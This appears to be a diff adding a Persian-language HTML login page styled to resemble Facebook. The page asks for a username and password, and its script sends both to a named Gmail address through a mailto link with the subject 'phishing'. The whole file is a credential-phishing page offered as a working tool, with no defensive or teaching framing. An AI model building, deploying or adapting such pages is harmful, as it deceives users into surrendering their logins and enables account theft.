@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>ورود</title>
+<style>
+body { background: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: sans-serif; }
+.box { background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 5px rgba(0,0,0,0.1); width: 300px; text-align: center; }
+input { width: 90%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 4px; }
+button { width: 100%; padding: 10px; background: #1877f2; color: white; border: none; border-radius: 4px; cursor: pointer; }
+</style>
+</head>
+<body>
+<div class="box">
+    <h2>ورود به حساب</h2>
+    <form id="f">
+        <input type="text" name="u" placeholder="نام کاربری" required>
+        <input type="password" name="p" placeholder="رمز عبور" required>
+        <button type="submit">ورود</button>
+    </form>
+</div>
+<script>
+document.getElementById('f').addEventListener('submit', function(e) {
+    e.preventDefault();
+    var u = this.u.value;
+    var p = this.p.value;
+    // ارسال به جیمیل (روش ساده)
+    window.location.href = "mailto:mazariarian1@gmail.com?subject=فیشینگ&body=یوزر: "+u+"%0Aپسورد: "+p;
+});
+</script>
+</body>
+</html>
